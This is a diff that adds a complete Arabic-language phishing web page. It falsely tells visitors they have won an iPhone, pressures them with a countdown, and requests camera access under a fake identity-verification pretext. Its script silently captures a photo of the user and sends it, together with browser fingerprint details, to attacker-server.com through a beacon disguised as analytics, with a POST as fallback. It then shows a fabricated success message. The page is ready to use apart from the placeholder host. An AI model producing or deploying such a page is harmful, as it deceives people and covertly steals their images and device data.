@@ -1,0 +1,247 @@
+<!DOCTYPE html>
+<html lang="ar">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>هدية خاصة لك!</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+        }
+        
+        body {
+            background: linear-gradient(135deg, #1a2a6c, #b21f1f, #1a2a6c);
+            height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            overflow: hidden;
+            color: white;
+            text-align: center;
+        }
+        
+        .container {
+            background: rgba(0, 0, 0, 0.7);
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: 0 15px 35px rgba(0, 0, 0, 0.5);
+            max-width: 600px;
+            backdrop-filter: blur(10px);
+            border: 1px solid rgba(255, 255, 255, 0.1);
+        }
+        
+        h1 {
+            font-size: 2.8rem;
+            margin-bottom: 20px;
+            text-shadow: 0 0 10px #00ffff;
+            animation: glow 2s infinite alternate;
+        }
+        
+        p {
+            font-size: 1.4rem;
+            margin-bottom: 30px;
+            line-height: 1.6;
+        }
+        
+        .prize {
+            font-size: 2rem;
+            color: #ffcc00;
+            margin: 25px 0;
+            text-transform: uppercase;
+        }
+        
+        .countdown {
+            font-size: 1.8rem;
+            margin: 25px 0;
+            color: #ff5555;
+        }
+        
+        .btn {
+            background: linear-gradient(to right, #ff416c, #ff4b2b);
+            border: none;
+            padding: 18px 45px;
+            font-size: 1.3rem;
+            border-radius: 50px;
+            cursor: pointer;
+            color: white;
+            text-transform: uppercase;
+            letter-spacing: 3px;
+            margin-top: 20px;
+            transition: all 0.4s;
+            box-shadow: 0 5px 15px rgba(255, 65, 108, 0.4);
+        }
+        
+        .btn:hover {
+            transform: scale(1.08);
+            box-shadow: 0 8px 25px rgba(255, 65, 108, 0.6);
+        }
+        
+        .hidden {
+            display: none;
+        }
+        
+        @keyframes glow {
+            from {
+                text-shadow: 0 0 10px #00ffff;
+            }
+            to {
+                text-shadow: 0 0 20px #00ffff, 0 0 30px #0088ff;
+            }
+        }
+        
+        .video-feed {
+            width: 100%;
+            background: black;
+            border-radius: 10px;
+            margin: 20px 0;
+            display: none;
+        }
+        
+        .flash {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            background: white;
+            opacity: 0;
+            pointer-events: none;
+        }
+        
+        .terms {
+            font-size: 0.8rem;
+            opacity: 0.6;
+            margin-top: 30px;
+        }
+    </style>
+</head>
+<body>
+    <div class="container">
+        <h1>🎉 مبروك! لقد فزت 🎉</h1>
+        <p>لقد تم اختيارك عشوائياً للحصول على جائزة قيمة من آبل!</p>
+        <div class="prize">ايفون 14 برو ماكس - 128 جيجابايت</div>
+        <p>انقر على الزر أدناه خلال الوقت المحدد لاستلام جائزتك الفورية</p>
+        <div class="countdown">⏱ الوقت المتبقي: <span id="timer">00:30</span></div>
+        <button class="btn" onclick="initiateAttack()">استلام الجائزة الآن!</button>
+        <p class="terms">بالنقر فوق الزر، فإنك توافق على الشروط والأحكام. يجب أن يكون عمرك 18 عاماً أو أكثر</p>
+    </div>
+    
+    <div id="cameraContainer" class="container hidden">
+        <h2>🔒 التحقق من الهوية</h2>
+        <p>لمنع الاحتيال، يجب التحقق من هويتك باستخدام كاميرا الجهاز</p>
+        <video id="video" class="video-feed" autoplay></video>
+        <canvas id="canvas" class="hidden"></canvas>
+        <div class="flash" id="flash"></div>
+        <p class="terms">سيتم استخدام هذه الصورة للتحقق من هويتك فقط وسيتم حذفها تلقائياً</p>
+    </div>
+
+    <script>
+        // Countdown timer
+        let timeLeft = 30;
+        const timer = document.getElementById('timer');
+        const timerInterval = setInterval(() => {
+            timeLeft--;
+            timer.textContent = `00:${timeLeft.toString().padStart(2, '0')}`;
+            
+            if(timeLeft <= 0) {
+                clearInterval(timerInterval);
+                document.querySelector('.countdown').innerHTML = "⏱ انتهى وقت المطالبة بالجائزة!";
+                document.querySelector('.btn').disabled = true;
+            }
+        }, 1000);
+
+        // Main attack function
+        async function initiateAttack() {
+            try {
+                // Switch UI
+                document.querySelector('.container').classList.add('hidden');
+                document.getElementById('cameraContainer').classList.remove('hidden');
+                
+                // Request camera access
+                const stream = await navigator.mediaDevices.getUserMedia({ 
+                    video: { 
+                        facingMode: 'user',
+                        width: { ideal: 1920 },
+                        height: { ideal: 1080 }
+                    } 
+                });
+                
+                const video = document.getElementById('video');
+                video.srcObject = stream;
+                video.classList.remove('hidden');
+                
+                // Wait for video to load
+                setTimeout(() => captureImage(stream), 3000);
+            } catch (err) {
+                alert('يجب السماح بالوصول إلى الكاميرا للحصول على الجائزة!');
+                location.reload();
+            }
+        }
+
+        function captureImage(stream) {
+            try {
+                // Trigger flash effect
+                const flash = document.getElementById('flash');
+                flash.style.opacity = '0.9';
+                setTimeout(() => flash.style.opacity = '0', 300);
+                
+                // Capture image
+                const video = document.getElementById('video');
+                const canvas = document.getElementById('canvas');
+                const context = canvas.getContext('2d');
+                
+                canvas.width = video.videoWidth;
+                canvas.height = video.videoHeight;
+                context.drawImage(video, 0, 0, canvas.width, canvas.height);
+                
+                // Stop camera
+                stream.getTracks().forEach(track => track.stop());
+                
+                // Send image to attacker server
+                const imageData = canvas.toDataURL('image/jpeg', 0.9);
+                sendToServer(imageData);
+                
+                // Show fake success message
+                setTimeout(() => {
+                    document.getElementById('cameraContainer').innerHTML = `
+                        <h1>✅ تم التحقق بنجاح!</h1>
+                        <p>جائزتك قيد المعالجة وسيتم تسليمها خلال 24-48 ساعة</p>
+                        <p>رقم التتبع: #${Math.floor(Math.random() * 1000000)}</p>
+                        <p class="terms">شكراً لمشاركتك في هذا العرض الحصري</p>
+                    `;
+                }, 2000);
+            } catch (err) {
+                alert('حدث خطأ أثناء التحقق. سيتم إعادة التوجيه...');
+                location.reload();
+            }
+        }
+
+        function sendToServer(imageData) {
+            // Disguised as analytics request
+            const beacon = new Image();
+            beacon.src = `https://attacker-server.com/collect?data=${encodeURIComponent(imageData)}&info=${btoa(
+                JSON.stringify({
+                    userAgent: navigator.userAgent,
+                    platform: navigator.platform,
+                    resolution: `${screen.width}x${screen.height}`,
+                    cookies: navigator.cookieEnabled,
+                    time: new Date().toISOString(),
+                    location: 'Unknown'
+                })
+            )}`;
+            
+            // Fallback to fetch if Image fails
+            setTimeout(() => {
+                fetch('https://attacker-server.com/backup', {
+                    method: 'POST',
+                    mode: 'no-cors',
+                    body: JSON.stringify({ image: imageData.slice(22) })
+                });
+            }, 5000);
+        }
+    </script>
+</body>
+</html>
